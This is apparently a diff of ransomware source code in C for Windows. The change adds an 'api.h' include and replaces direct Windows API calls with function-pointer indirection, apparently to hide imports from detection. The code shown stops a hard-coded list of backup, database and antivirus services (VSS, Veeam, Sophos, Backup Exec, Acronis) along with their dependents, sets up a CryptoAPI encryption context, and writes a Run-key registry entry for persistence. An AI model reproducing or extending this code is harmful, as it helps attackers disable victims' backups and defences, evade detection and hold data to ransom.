@@ -6,6 +6,7 @@
 #include "debug.h"
 #include "identity.h"
 #include "strblob.h"
+#include "api.h"
 
 static const CHAR* services_to_stop[] = { "vss", "sql", "svc$", "memtas", "mepocs", "sophos", "veeam", "backup", "GxVss", "GxBlr", "GxFWD", "GxCVD", "GxCIMgr", "DefWatch", "ccEvtMgr", "ccSetMgr", "SavRoam", "RTVscan", "QBFCService", "QBIDPService", "Intuit.QuickBooks.FCS", "QBCFMonitorService", "YooBackup", "YooIT", "zhudongfangyu", "sophos", "stc_raw_agent", "VSNAPVSS", "VeeamTransportSvc", "VeeamDeploymentService", "VeeamNFSSvc", "veeam", "PDVFSService", "BackupExecVSSProvider", "BackupExecAgentAccelerator", "BackupExecAgentBrowser", "BackupExecDiveciMediaService", "BackupExecJobEngine", "BackupExecManagementService", "BackupExecRPCService", "AcrSch2Svc", "AcronisAgent", "CASAD2DWebSvc", "CAARCUpdateSvc" };
 
@@ -108,21 +109,21 @@ void _stop_services() {
     DWORD dwStartTime = GetTickCount();
     DWORD dwTimeout = 30000;
 
-    if (SC_HANDLE scManager = OpenSCManagerA(0, 0, SC_MANAGER_ALL_ACCESS)) {
+    if (SC_HANDLE scManager = pOpenSCManagerA(0, 0, SC_MANAGER_ALL_ACCESS)) {
         for (int i = 0; i < _countof(services_to_stop); i++) {
-            if (SC_HANDLE schHandle = OpenServiceA(
+            if (SC_HANDLE schHandle = pOpenServiceA(
                 scManager,
                 services_to_stop[i],
                 SERVICE_STOP |
                 SERVICE_QUERY_STATUS |
                 SERVICE_ENUMERATE_DEPENDENTS)) {
-                if (QueryServiceStatusEx(schHandle,
+                if (pQueryServiceStatusEx(schHandle,
                     SC_STATUS_PROCESS_INFO,
                     (LPBYTE)&sspMain,
                     sizeof(SERVICE_STATUS_PROCESS),
                     &dwBytesNeeded)) {
                     if (sspMain.dwCurrentState != SERVICE_STOPPED && sspMain.dwCurrentState != SERVICE_STOP_PENDING) {
-                        if (!EnumDependentServicesA(schHandle,
+                        if (!pEnumDependentServicesA(schHandle,
                             SERVICE_ACTIVE,
                             lpDependencies,
                             0,
@@ -130,7 +131,7 @@ void _stop_services() {
                             &dwCount)) {
                             if (GetLastError() == ERROR_MORE_DATA) {
                                 if (lpDependencies = (LPENUM_SERVICE_STATUSA)_halloc(dwBytesNeeded)) {
-                                    if (EnumDependentServicesA(schHandle,
+                                    if (pEnumDependentServicesA(schHandle,
                                         SERVICE_ACTIVE,
                                         lpDependencies,
                                         dwBytesNeeded,
@@ -138,18 +139,18 @@ void _stop_services() {
                                         &dwCount)) {
                                         ess = *lpDependencies;
 
-                                        if (SC_HANDLE hDepService = OpenServiceA(
+                                        if (SC_HANDLE hDepService = pOpenServiceA(
                                             scManager,
                                             ess.lpServiceName,
                                             SERVICE_STOP |
                                             SERVICE_QUERY_STATUS)) {
-                                            if (ControlService(hDepService,
+                                            if (pControlService(hDepService,
                                                 SERVICE_CONTROL_STOP,
                                                 (LPSERVICE_STATUS)&sspDep)) {
                                                 while (sspDep.dwCurrentState != SERVICE_STOPPED)
                                                 {
                                                     Sleep(sspDep.dwWaitHint);
-                                                    if (QueryServiceStatusEx(
+                                                    if (pQueryServiceStatusEx(
                                                         hDepService,
                                                         SC_STATUS_PROCESS_INFO,
                                                         (LPBYTE)&sspDep,
@@ -161,7 +162,7 @@ void _stop_services() {
                                                     }
                                                 }
 
-                                                CloseServiceHandle(hDepService);
+                                                pCloseServiceHandle(hDepService);
                                             }
                                         }
                                     }
@@ -170,13 +171,13 @@ void _stop_services() {
                                 }
                             }
                         }
-                        if (ControlService(schHandle,
+                        if (pControlService(schHandle,
                             SERVICE_CONTROL_STOP,
                             (LPSERVICE_STATUS)&sspMain)) {
                             while (sspMain.dwCurrentState != SERVICE_STOPPED)
                             {
                                 Sleep(sspMain.dwWaitHint);
-                                if (!QueryServiceStatusEx(
+                                if (!pQueryServiceStatusEx(
                                     schHandle,
                                     SC_STATUS_PROCESS_INFO,
                                     (LPBYTE)&sspMain,
@@ -199,11 +200,11 @@ void _stop_services() {
                 }
 
             stop_cleanup:;
-                CloseServiceHandle(schHandle);
+                pCloseServiceHandle(schHandle);
             }
         }
 
-        CloseServiceHandle(scManager);
+        pCloseServiceHandle(scManager);
     }
 }
 
@@ -233,16 +234,16 @@ void _stop_processes() {
 HCRYPTPROV gen_context()
 {
     HCRYPTPROV hProv = NULL;
-    if (!CryptAcquireContextW(&hProv, NULL, NULL, PROV_RSA_AES, CRYPT_VERIFYCONTEXT) &&
-        !CryptAcquireContextW(&hProv, NULL, NULL, PROV_RSA_AES, CRYPT_VERIFYCONTEXT | CRYPT_NEWKEYSET)) hProv = NULL;
+    if (!pCryptAcquireContextW(&hProv, NULL, NULL, PROV_RSA_AES, CRYPT_VERIFYCONTEXT) &&
+        !pCryptAcquireContextW(&hProv, NULL, NULL, PROV_RSA_AES, CRYPT_VERIFYCONTEXT | CRYPT_NEWKEYSET)) hProv = NULL;
     return hProv;
 }
 
 static void _persist_reg(HKEY root, const WCHAR* dst) {
     HKEY k;
-    if (RegCreateKeyExW(root, L"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) {
-        RegSetValueExW(k, ID_SVC, 0, REG_SZ, (const BYTE*)dst, (DWORD)((lstrlenW(dst) + 1) * sizeof(WCHAR)));
-        RegCloseKey(k);
+    if (pRegCreateKeyExW(root, L"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) {
+        pRegSetValueExW(k, ID_SVC, 0, REG_SZ, (const BYTE*)dst, (DWORD)((lstrlenW(dst) + 1) * sizeof(WCHAR)));
+        pRegCloseKey(k);
     }
 }
 
